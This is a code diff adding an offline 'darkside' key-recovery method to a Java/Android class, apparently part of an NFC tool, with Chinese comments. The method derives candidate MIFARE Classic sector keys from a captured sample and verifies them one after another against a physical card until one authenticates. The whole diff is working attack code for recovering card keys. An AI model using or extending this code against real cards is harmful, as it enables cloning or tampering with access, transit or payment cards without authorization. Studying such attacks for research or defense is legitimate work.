@@ -88,6 +88,83 @@ public class DarksideAttack {
         return true;
     }
 
+    /** 離線樣本還原：不碰 NFC 硬體，直接用 DarksideSample 走 common prefix → 候選 → 驗證 */
+    public static Result attackOffline(DarksideSample sample, Tag tag, boolean targetKeyA,
+                                       AtomicBoolean cancel, Progress p) {
+        Result r = new Result();
+        if (sample == null) {
+            r.code = "BAD_SAMPLE";
+            r.message = "樣本為空";
+            return r;
+        }
+        r.targetSector = sample.sector;
+        try {
+            int uid = sample.uidInt();
+            String uidHex = sample.uid;
+
+            if (p != null) p.onProgress("common prefix 還原中…");
+            int[] states = DarksideCore.candidates(sample.pfx(), sample.rr(), sample.ks, sample.par);
+            if (states.length == 0) {
+                r.code = "NOT_FOUND";
+                r.message = "common prefix 沒有候選狀態（樣本不足或不一致）";
+                return r;
+            }
+
+            String[] keys = DarksideCore.keysFromStates(states, sample.nt, uid);
+            if (tag == null) {
+                r.code = "NO_CARD";
+                StringBuilder sb = new StringBuilder();
+                sb.append("沒有卡片可驗證；候選 ").append(keys.length).append(" 把：");
+                for (int i = 0; i < Math.min(3, keys.length); i++) sb.append(' ').append(keys[i]);
+                r.message = sb.toString();
+                return r;
+            }
+
+            MifareClassic mfc = MifareClassic.get(tag);
+            if (mfc == null) {
+                r.code = "NOT_CLASSIC";
+                r.message = "這張卡不是 MIFARE Classic";
+                return r;
+            }
+
+            int verified = 0;
+            for (int i = 0; i < keys.length && verified < MAX_VERIFY; i++) {
+                if (i % BATCH == 0) {
+                    if (cancelled(cancel)) { r.verified = verified; return cancelledResult(r); }
+                    if (p != null) p.onProgress("已驗證 " + verified + " / " + keys.length + " 個候選");
+                }
+                String kHex = keys[i];
+                String vKey = uidHex + "|" + sample.sector + "|" + (targetKeyA ? "A" : "B") + "|" + kHex;
+                if (VERIFIED.containsKey(vKey)) continue;
+                verified++;
+                byte[] k = NfcUid.fromHex(kHex);
+                boolean ok = targetKeyA
+                        ? mfc.authenticateSectorWithKeyA(sample.sector, k)
+                        : mfc.authenticateSectorWithKeyB(sample.sector, k);
+                if (ok) {
+                    VERIFIED.put(vKey, "1");
+                    r.ok = true;
+                    r.verified = verified;
+                    r.code = "OK";
+                    if (targetKeyA) r.keyA = kHex; else r.keyB = kHex;
+                    r.message = "離線樣本還原成功（sector " + sample.sector + " " + (targetKeyA ? "A" : "B")
+                            + "，已驗證 " + verified + " 個候選）";
+                    return r;
+                }
+                VERIFIED.put(vKey, "0");
+            }
+
+            r.verified = verified;
+            r.code = "NOT_FOUND";
+            r.message = "離線樣本還原失敗（已驗證 " + verified + " 個候選）";
+            return r;
+        } catch (Exception e) {
+            r.code = "ERROR";
+            r.message = "錯誤：" + e.getMessage();
+            return r;
+        }
+    }
+
     /** 對指定扇區（key A 或 B）做 darkside 攻擊 */
     public static Result attack(Tag tag, int targetSector, boolean targetKeyA,
                                 AtomicBoolean cancel, Progress p) {
